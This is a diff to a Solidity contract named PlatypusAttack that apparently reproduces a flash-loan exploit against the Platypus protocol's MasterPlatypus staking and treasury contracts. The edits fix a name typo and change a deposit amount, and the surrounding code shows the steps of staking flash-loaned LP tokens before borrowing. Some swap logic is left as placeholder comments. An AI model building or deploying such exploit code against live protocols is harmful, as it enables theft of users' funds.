@@ -70,7 +70,7 @@ interface IplatupusTreasury {
     function borrow(IERC20 _token, uint256 _borrowAmount) external;
 }
 
-contract PlatypusAtack {
+contract PlatypusAttack {
 
     address proposer;
 
@@ -147,7 +147,7 @@ contract PlatypusAtack {
         uint256[] calldata amounts,
         uint256[] calldata premiums,
         address initiator,
-        bytes calldata params
+        bytes calldata
     ) external returns (bool) {
         // Step 2: Swap USDC for other tokens
         // Implement the swap logic here using Uniswap or any other DEX
@@ -168,7 +168,7 @@ contract PlatypusAtack {
         uint256 pid = MASTER_PLATYPUS.getPoolId(lpTokenAddress);
         console.log("Pool ID: ", pid);
         IERC20(lpTokenAddress).approve(address(MASTER_PLATYPUS), type(uint256).max); // Approve MasterPlatypus to spend LP tokens
-        MASTER_PLATYPUS.deposit(pid, IERC20(lpTokenAddress).balanceOf(address(this))); // Stake all LP tokens in MasterPlatypus - could also use lp_amount
+        MASTER_PLATYPUS.deposit(pid, lp_amount); // Stake all LP tokens in MasterPlatypus - could also use IERC20(lpTokenAddress).balanceOf(address(this))
 
 
         IplatupusTreasury.PositionView memory position = PLATYPUS_TREASURE.positionView(address(this), IERC20(lpTokenAddress));
